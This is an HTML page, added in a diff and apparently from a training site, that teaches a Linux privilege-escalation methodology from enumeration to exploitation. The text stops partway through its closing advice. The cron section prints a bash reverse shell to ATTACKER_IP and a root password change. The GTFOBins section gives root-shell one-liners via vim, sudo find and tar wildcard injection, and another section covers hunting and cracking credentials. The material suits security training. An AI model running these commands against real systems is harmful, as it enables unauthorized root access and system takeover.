@@ -1,0 +1,1269 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Linux Privilege Escalation Methodology - CYBRED Academy</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+/* Scrollbar width */
+::-webkit-scrollbar {
+    width: 6px;
+    height: 6px;
+}
+
+/* Track */
+::-webkit-scrollbar-track {
+    background: transparent;
+}
+
+/* Thumb */
+::-webkit-scrollbar-thumb {
+    background: #ff2b2b;
+    border-radius: 999px;
+}
+
+/* Hover */
+::-webkit-scrollbar-thumb:hover {
+    background: #ff4040;
+}
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+html{
+    scroll-behavior:smooth;
+}
+
+body{
+    font-family:'Inter',sans-serif;
+    background:#050505;
+    color:#fff;
+    overflow-x:hidden;
+}
+
+.container{
+    width:min(1200px,92%);
+    margin:auto;
+}
+
+section{
+    padding:80px 0;
+}
+
+.section-title{
+    text-align:center;
+    margin-bottom:50px;
+}
+
+.section-title h2{
+    font-size:2.3rem;
+    color:#ff2b2b;
+    margin-bottom:10px;
+}
+
+.section-title p{
+    color:#bbb;
+}
+
+/* Navbar */
+
+.navbar{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    z-index:1000;
+    background:rgba(5,5,5,.95);
+    backdrop-filter:blur(10px);
+    border-bottom:1px solid #151515;
+}
+
+.nav-container{
+    width:min(1200px,92%);
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    height:75px;
+}
+
+.nav-logo img{
+    height:80px;
+    width:auto;
+    display:block;
+}
+
+.nav-links{
+    display:flex;
+    gap:25px;
+}
+
+.nav-links a{
+    color:#fff;
+    text-decoration:none;
+    transition:.3s;
+    font-weight:600;
+}
+
+.nav-links a:hover{
+    color:#ff2b2b;
+}
+
+.hero{
+    padding-top:100px !important;
+}
+
+@media(max-width:768px){
+
+    .nav-container{
+        flex-direction:column;
+        height:auto;
+        padding:15px 0;
+        gap:10px;
+    }
+
+    .nav-links{
+        gap:15px;
+        flex-wrap:wrap;
+        justify-content:center;
+    }
+
+    .nav-links a{
+        font-size:.95rem;
+    }
+
+}
+
+.hero{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:
+    radial-gradient(circle at center,
+    rgba(255,0,0,.18),
+    transparent 45%),
+    #050505;
+}
+
+.hero-icon{
+    font-size:5rem;
+    margin-bottom:30px;
+    display:block;
+}
+
+.hero h1{
+    font-size:clamp(2.5rem,5vw,4.5rem);
+    margin-bottom:20px;
+}
+
+.hero p{
+    max-width:850px;
+    margin:auto;
+    color:#d0d0d0;
+    font-size:1.1rem;
+    line-height:2;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(320px,1fr));
+    gap:25px;
+}
+
+.card{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:25px;
+    transition:.3s;
+}
+
+.card:hover{
+    transform:translateY(-6px);
+    border-color:#ff2b2b;
+}
+
+.card h3{
+    color:#ff2b2b;
+    margin-bottom:15px;
+    font-size:1.4rem;
+}
+
+.card p{
+    color:#ddd;
+    line-height:1.9;
+    margin-bottom:15px;
+}
+
+.card ul{
+    padding-right:0;
+    padding-left:20px;
+    list-style-type:none;
+}
+
+.card li{
+    margin-bottom:10px;
+    color:#ddd;
+    position:relative;
+    padding-left:20px;
+}
+
+.card li::before{
+    content:"▸";
+    position:absolute;
+    left:0;
+    color:#ff2b2b;
+}
+
+.highlight{
+    background:#0d0d0d;
+}
+
+.code-block{
+    background:#000;
+    border:1px solid #222;
+    border-radius:12px;
+    padding:20px;
+    margin:20px 0;
+    overflow-x:auto;
+}
+
+.code-block pre{
+    font-family:'Courier New',monospace;
+    font-size:0.9rem;
+    color:#00ff00;
+    line-height:1.8;
+}
+
+.code-label{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:4px 12px;
+    border-radius:6px;
+    font-size:0.8rem;
+    font-weight:600;
+    margin-bottom:10px;
+}
+
+.step-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:35px;
+    height:35px;
+    border-radius:50%;
+    text-align:center;
+    line-height:35px;
+    font-weight:700;
+    margin-right:10px;
+}
+
+.warning-box{
+    background:rgba(255,43,43,0.1);
+    border-left:4px solid #ff2b2b;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.warning-box strong{
+    color:#ff2b2b;
+    display:block;
+    margin-bottom:8px;
+}
+
+.note-box{
+    background:rgba(255,255,255,0.05);
+    border-left:4px solid #666;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.note-box strong{
+    color:#fff;
+    display:block;
+    margin-bottom:8px;
+}
+
+footer{
+    text-align:center;
+    padding:30px;
+    border-top:1px solid #111;
+    color:#777;
+}
+
+@media(max-width:768px){
+
+    section{
+        padding:60px 0;
+    }
+
+    .hero{
+        min-height:auto;
+        padding:70px 0;
+    }
+
+    .hero-icon{
+        font-size:3.5rem;
+    }
+
+    .hero p{
+        font-size:1rem;
+    }
+
+    .section-title h2{
+        font-size:1.8rem;
+    }
+
+}
+
+.toc{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin-bottom:40px;
+}
+
+.toc h3{
+    color:#ff2b2b;
+    margin-bottom:20px;
+    font-size:1.5rem;
+}
+
+.toc ul{
+    list-style-type:none;
+}
+
+.toc li{
+    margin-bottom:12px;
+}
+
+.toc a{
+    color:#ddd;
+    text-decoration:none;
+    transition:.3s;
+    display:block;
+    padding:8px 15px;
+    border-radius:8px;
+}
+
+.toc a:hover{
+    background:#1a1a1a;
+    color:#ff2b2b;
+    padding-left:25px;
+}
+
+.flow-box{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin:20px 0;
+    text-align:center;
+}
+
+.flow-step{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:12px 20px;
+    border-radius:10px;
+    margin:8px;
+    font-weight:700;
+    transition:.3s;
+}
+
+.flow-step:hover{
+    transform:translateY(-3px);
+    background:#ff4040;
+}
+
+.flow-arrow{
+    color:#ff2b2b;
+    font-size:1.5rem;
+    margin:0 10px;
+}
+
+.phase-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:45px;
+    height:45px;
+    border-radius:50%;
+    text-align:center;
+    line-height:45px;
+    font-weight:800;
+    font-size:1.2rem;
+    margin-left:15px;
+}
+
+.guide-links{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(280px,1fr));
+    gap:20px;
+    margin:30px 0;
+}
+
+.guide-link{
+    background:#111;
+    border:2px solid #222;
+    border-radius:12px;
+    padding:20px;
+    text-align:center;
+    transition:.3s;
+    text-decoration:none;
+    color:#fff;
+}
+
+.guide-link:hover{
+    border-color:#ff2b2b;
+    transform:translateY(-4px);
+    background:#1a1a1a;
+}
+
+.guide-link h4{
+    color:#ff2b2b;
+    margin-bottom:10px;
+    font-size:1.2rem;
+}
+
+.guide-link p{
+    color:#bbb;
+    font-size:0.9rem;
+}
+
+</style>
+</head>
+
+<body>
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="index.html" class="nav-logo">
+                <img src="CYBRED.png" alt="CYBRED">
+            </a>
+            <div class="nav-links">
+                <a href="sudo_privesc_guide.html">Sudo</a>
+                <a href="PATH_Hijacking_guide.html">PATH</a>
+                <a href="Capabilities_privesc_guide.html">Capabilities</a>
+                <a href="Cron_privesc_guide.html">Cron</a>
+                <a href="NFS_PrivEsc_guide.html">NFS</a>
+            </div>
+        </div>
+    </nav>
+
+<!-- HERO -->
+
+<section class="hero" id="top">
+    <div class="container">
+        <span class="hero-icon">🎯</span>
+        <h1>Linux Privilege Escalation Methodology</h1>
+        <p>
+            A comprehensive and structured methodology for privilege escalation on Linux systems.
+            Covering all common paths from enumeration to exploitation, with a clear thinking framework
+            that helps you understand why each step matters, not just memorizing commands.
+        </p>
+    </div>
+</section>
+
+<!-- TABLE OF CONTENTS -->
+
+<section>
+    <div class="container">
+        <div class="toc">
+            <h3>📑 Table of Contents</h3>
+            <ul>
+                <li><a href="#phase1">Phase 1: Enumeration (System Information)</a></li>
+                <li><a href="#phase2">Phase 2: Files (SUID, Capabilities, Writable, PATH)</a></li>
+                <li><a href="#phase3">Phase 3: Cron Jobs</a></li>
+                <li><a href="#phase4">Phase 4: Processes (pspy)</a></li>
+                <li><a href="#phase5">Phase 5: Services</a></li>
+                <li><a href="#phase6">Phase 6: NFS</a></li>
+                <li><a href="#phase7">Phase 7: Public Exploits</a></li>
+                <li><a href="#phase8">Phase 8: Credentials</a></li>
+                <li><a href="#phase9">Phase 9: Configurations</a></li>
+                <li><a href="#phase10">Phase 10: GTFOBins</a></li>
+                <li><a href="#flow">Thinking Flow</a></li>
+                <li><a href="#methodology">Recommended Methodology</a></li>
+            </ul>
+        </div>
+
+        <div class="guide-links">
+            <a href="sudo_privesc_guide.html" class="guide-link">
+                <h4>🔐 Sudo Privilege Escalation</h4>
+                <p>Exploiting misconfigured sudo permissions</p>
+            </a>
+            <a href="PATH_Hijacking_guide.html" class="guide-link">
+                <h4>🛤️ PATH Hijacking</h4>
+                <p>Abusing PATH environment variable</p>
+            </a>
+            <a href="Capabilities_privesc_guide.html" class="guide-link">
+                <h4>⚙️ Capabilities</h4>
+                <p>Exploiting Linux capabilities</p>
+            </a>
+            <a href="Cron_privesc_guide.html" class="guide-link">
+                <h4>⏰ Cron Jobs</h4>
+                <p>Abusing scheduled tasks</p>
+            </a>
+            <a href="NFS_PrivEsc_guide.html" class="guide-link">
+                <h4>📁 NFS Shares</h4>
+                <p>Exploiting NFS misconfigurations</p>
+            </a>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 1: ENUMERATION -->
+
+<section id="phase1">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">1</span> Enumeration - System Information</h2>
+            <p>First step: Understand the environment you're in</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🖥️ Basic System Information</h3>
+                <p>Start by gathering basic system information:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>whoami
+id
+hostname
+uname -a
+cat /etc/os-release
+pwd</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Ask yourself:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>Who am I? (user id, groups)</li>
+                        <li>Where am I? (current directory, hostname)</li>
+                        <li>What's the Kernel Version? (uname -a)</li>
+                        <li>Ubuntu, Debian, or CentOS? (os-release)</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>👥 Users</h3>
+                <p>See who exists on the system:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>cat /etc/passwd</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Look for:</strong>
+                    <ul style="margin-top:10px;">
+                        <li><strong>bash users</strong> - Users with real shell access</li>
+                        <li><strong>service accounts</strong> - Service accounts</li>
+                        <li><strong>home directories</strong> - Home directories (might contain secrets)</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔑 Sudo - First Thing After That</h3>
+                <p>This is the most important step at the beginning:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>sudo -l</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ If there's something...</strong>
+                    <ul style="margin-top:10px;">
+                        <li><strong>Stop.</strong> Don't continue</li>
+                        <li>Go to <a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a></li>
+                        <li>Search for the binary that appeared</li>
+                        <li>If you can exploit it... you're done</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 2: FILES -->
+
+<section class="highlight" id="phase2">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">2</span> Files - Files and Permissions</h2>
+            <p>SUID, Capabilities, Writable Files, PATH Hijacking</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔒 SUID Binaries</h3>
+                <p>Search for files with SUID bit set:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>find / -type f -perm -4000 2>/dev/null</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 For each strange binary:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>Go to <a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a></li>
+                        <li>Search for it in the SUID section</li>
+                        <li>Is there a SUID exploit?</li>
+                        <li>If yes... exploit it</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>⚙️ Capabilities</h3>
+                <p>Search for binaries with dangerous capabilities:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>getcap -r / 2>/dev/null</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ If you find:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>python</li>
+                        <li>perl</li>
+                        <li>vim</li>
+                        <li>tar</li>
+                    </ul>
+                    <p style="margin-top:10px;">↓ Go to GTFOBins → Capabilities</p>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>✏️ Writable Files</h3>
+                <p>Search for writable files:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>find / -writable 2>/dev/null</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Especially in:</strong>
+                    <ul style="margin-top:10px;">
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/etc</code></li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/opt</code></li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/usr/local</code></li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/var/local</code></li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🛤️ PATH Hijacking</h3>
+                <p>Check the PATH variable:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>echo $PATH</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Ask yourself:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>Is <code style="background:#222;padding:2px 6px;border-radius:4px;">/tmp</code> or <code style="background:#222;padding:2px 6px;border-radius:4px;">/home/user</code> in PATH?</li>
+                        <li>Is there a binary using commands without absolute path?</li>
+                        <li>If yes... you can do PATH Hijacking</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 3: CRON -->
+
+<section id="phase3">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">3</span> Cron Jobs</h2>
+            <p>Scheduled tasks - a common source of privilege escalation</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>⏰ Basic Check</h3>
+                <p>First thing:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>cat /etc/crontab</pre>
+                </div>
+                <p>Then:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>/etc/cron.d/
+/etc/cron.daily/
+/etc/cron.hourly/
+/etc/cron.weekly/
+/etc/cron.monthly/</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔍 What to look for</h3>
+                <ul>
+                    <li><strong>Writable Scripts</strong> - Scripts you can modify</li>
+                    <li><strong>Missing Scripts</strong> - Deleted scripts but cron is still running</li>
+                    <li><strong>Wildcards</strong> - Using tar, rsync with *</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ Classic scenario:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>Found <code style="background:#222;padding:2px 6px;border-radius:4px;">root backup.sh</code></li>
+                        <li>↓ <code style="background:#222;padding:2px 6px;border-radius:4px;">ls -l backup.sh</code></li>
+                        <li>If Writable</li>
+                        <li>↓ Root Shell 🎉</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>💥 Exploitation</h3>
+                <p>If you find a writable script:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Reverse shell
+bash -i >& /dev/tcp/ATTACKER_IP/6666 0>&1
+
+# Or change root password
+echo "root:newpass" | chpasswd</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Wait a minute</strong>
+                    The cron job will execute automatically and you'll get the shell.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 4: PROCESSES -->
+
+<section class="highlight" id="phase4">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">4</span> Processes</h2>
+            <p>Using pspy64 to discover hidden processes</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>👁️ pspy64</h3>
+                <p>Run it and leave it for a minute:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>./pspy64</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Ask yourself:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>Is Root running bash?</li>
+                        <li>Is Root running tar?</li>
+                        <li>Is Root running rsync?</li>
+                        <li>Is Root running backup/cleanup?</li>
+                        <li>Is Root running python?</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔎 If you find a Script</h3>
+                <p>Follow this path:</p>
+                <div class="note-box">
+                    <strong>📋 Steps:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>↓ Check <code style="background:#222;padding:2px 6px;border-radius:4px;">ls -l</code></li>
+                        <li>↓ Is it Writable?</li>
+                        <li>↓ Open it</li>
+                        <li>↓ Is there a Wildcard?</li>
+                        <li>↓ Is there PATH?</li>
+                        <li>↓ Is there a binary I can exploit?</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Common Examples</h3>
+                <ul>
+                    <li><strong>backup.sh</strong> - Backup script using tar with *</li>
+                    <li><strong>cleanup.sh</strong> - Cleanup script using find</li>
+                    <li><strong>monitor.sh</strong> - Monitoring script using ps/ls</li>
+                    <li><strong>sync.sh</strong> - Sync script using rsync</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ Tip:</strong>
+                    If the script uses wildcard (*) with tar or rsync, you can exploit wildcard injection.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 5: SERVICES -->
+
+<section id="phase5">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">5</span> Services</h2>
+            <p>Checking services and open ports</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔌 Check Ports</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>ss -tulnp
+# or
+netstat -tulnp</pre>
+                </div>
+                <p>Check open ports.</p>
+            </div>
+
+            <div class="card">
+                <h3>⚙️ Who's running them</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>ps aux</pre>
+                </div>
+                <p>See who's running each service (root? user?).</p>
+                <div class="note-box">
+                    <strong>💡 Ask yourself:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>Is there a service running as root exposed to the internet?</li>
+                        <li>Is there a service misconfiguration?</li>
+                        <li>Is there outdated software?</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔍 Common Services</h3>
+                <ul>
+                    <li><strong>SSH (22)</strong> - Weak? keys?</li>
+                    <li><strong>HTTP (80/443)</strong> - web apps?</li>
+                    <li><strong>MySQL (3306)</strong> - credentials?</li>
+                    <li><strong>Redis (6379)</strong> - unauthenticated?</li>
+                    <li><strong>Docker (2375)</strong> - exposed API?</li>
+                    <li><strong>NFS (2049)</strong> - no_root_squash?</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 6: NFS -->
+
+<section class="highlight" id="phase6">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">6</span> NFS - Network File Sharing</h2>
+            <p>Network file sharing and privilege escalation vectors</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📁 Check</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>cat /etc/exports</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ If you find:</strong>
+                    <p style="margin-top:10px;"><code style="background:#222;padding:2px 6px;border-radius:4px;">no_root_squash</code></p>
+                    <p style="margin-top:10px;">↓ Know that there's a possibility of Root SUID from your machine.</p>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>💥 Exploitation</h3>
+                <div class="note-box">
+                    <strong>📋 Steps:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>From your machine: <code style="background:#222;padding:2px 6px;border-radius:4px;">showmount -e TARGET</code></li>
+                        <li>Mount the share</li>
+                        <li>Write a simple C program (setuid(0))</li>
+                        <li>Compile: <code style="background:#222;padding:2px 6px;border-radius:4px;">gcc -static</code></li>
+                        <li>Run <code style="background:#222;padding:2px 6px;border-radius:4px;">chmod +s</code></li>
+                        <li>Execute on target → Root Shell 🎉</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 7: PUBLIC EXPLOITS -->
+
+<section id="phase7">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">7</span> Public Exploits</h2>
+            <p>Exploiting known vulnerabilities in Kernel and Services</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔍 Gather Information</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>uname -a</pre>
+                </div>
+                <p>You'll use this information to search for exploits.</p>
+            </div>
+
+            <div class="card">
+                <h3>🛠️ Tools</h3>
+                <ul>
+                    <li><strong>Linux Exploit Suggester</strong> - Suggests exploits based on kernel</li>
+                    <li><strong>LinPEAS</strong> - Automated enumeration</li>
+                    <li><strong>searchsploit</strong> - Search in Exploit-DB</li>
+                    <li><strong>GitHub</strong> - Recent exploits</li>
+                    <li><strong>CVE databases</strong> - Documented vulnerabilities</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ Warning:</strong>
+                    Kernel exploits can break the system. Use them as a last resort.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📋 Order</h3>
+                <div class="note-box">
+                    <strong>📝 Steps:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>1. <code style="background:#222;padding:2px 6px;border-radius:4px;">uname -a</code></li>
+                        <li>2. Linux Exploit Suggester</li>
+                        <li>3. LinPEAS</li>
+                        <li>4. searchsploit</li>
+                        <li>5. GitHub</li>
+                        <li>6. CVE lookup</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 8: CREDENTIALS -->
+
+<section class="highlight" id="phase8">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">8</span> Credentials</h2>
+            <p>Searching for stored passwords and keys</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔑 Look for</h3>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">.history</code> - Command history</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">bash_history</code> - Bash history</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">ssh/</code> - SSH keys</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">keys</code> - Public keys</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">config</code> - Configuration files</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">.env</code> - Environment variables</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🔎 Search for Passwords</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>grep -Ri password / 2>/dev/null</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Common locations:</strong>
+                    <ul style="margin-top:10px;">
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/etc/passwd</code></li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/etc/shadow</code> (if you can read it)</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">~/.ssh/id_rsa</code></li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/var/www/html/config.php</code></li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/opt/*/config.yml</code></li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔐 SSH Keys</h3>
+                <p>If you find a private key:</p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>chmod 600 id_rsa
+ssh -i id_rsa user@target</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ If the key is protected by passphrase:</strong>
+                    Use <code style="background:#222;padding:2px 6px;border-radius:4px;">ssh2john</code> and <code style="background:#222;padding:2px 6px;border-radius:4px;">john</code> to crack it.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 9: CONFIGURATIONS -->
+
+<section id="phase9">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">9</span> Configurations</h2>
+            <p>Checking configuration files for sensitive information</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📂 Important Locations</h3>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/opt</code></li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/etc</code></li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;">/usr/local</code></li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🔍 Especially</h3>
+                <ul>
+                    <li><strong>config</strong> - Configuration files</li>
+                    <li><strong>backup</strong> - Backup files</li>
+                    <li><strong>scripts</strong> - Custom scripts</li>
+                </ul>
+                <div class="note-box">
+                    <strong>💡 Tip:</strong>
+                    Developers sometimes put credentials in config files or backup files.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🛠️ Useful Commands</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Search for config files
+find / -name "*config*" -type f 2>/dev/null
+
+# Search for backup files
+find / -name "*backup*" -type f 2>/dev/null
+
+# Search for .env files
+find / -name ".env" -type f 2>/dev/null</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- PHASE 10: GTFOBins -->
+
+<section class="highlight" id="phase10">
+    <div class="container">
+        <div class="section-title">
+            <h2><span class="phase-number">10</span> GTFOBins - The Main Reference</h2>
+            <p>Every binary you see... search for it in GTFOBins</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📚 Common Binaries</h3>
+                <ul>
+                    <li>tar</li>
+                    <li>find</li>
+                    <li>vim</li>
+                    <li>less</li>
+                    <li>nano</li>
+                    <li>python</li>
+                    <li>perl</li>
+                    <li>ruby</li>
+                    <li>awk</li>
+                    <li>cp</li>
+                    <li>mv</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>📋 Steps</h3>
+                <div class="note-box">
+                    <strong>📝 For each binary:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>↓ Open <a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a></li>
+                        <li>↓ Check Sudo</li>
+                        <li>↓ Check SUID</li>
+                        <li>↓ Check Capabilities</li>
+                    </ul>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Important:</strong>
+                    GTFOBins is the best reference for exploiting binaries in Linux. Bookmark it.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>💡 Quick Examples</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># vim with SUID
+vim -c ':py3 import os; os.setuid(0); os.execl("/bin/sh", "sh")'
+
+# find with sudo
+sudo find / -exec /bin/sh \;
+
+# tar with wildcard
+touch /tmp/--checkpoint=1
+touch /tmp/--checkpoint-action=exec=/bin/sh</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- FLOW -->
+
+<section id="flow">
+    <div class="container">
+        <div class="section-title">
+            <h2>🧠 Thinking Flow</h2>
+            <p>The logical path for privilege escalation</p>
+        </div>
+
+        <div class="flow-box">
+            <span class="flow-step">System</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Users</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">sudo -l</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">SUID</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Capabilities</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Writable Files</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Cron</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">pspy</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Processes</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">PATH Hijacking</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Services</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">NFS</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Credentials</span>
+            <span class="flow-arrow">↓</span>
+            <span class="flow-step">Public Exploits</span>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3> The Most Important Thing</h3>
+                <div class="warning-box">
+                    <strong>⚠️ Don't start with tools!</strong>
+                    <p style="margin-top:10px;">Many people as soon as they get in run:</p>
+                    <p style="margin-top:10px;"><code style="background:#222;padding:2px 6px;border-radius:4px;">linpeas.sh</code></p>
+                    <p style="margin-top:10px;">and wait for the report.</p>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Advice:</strong>
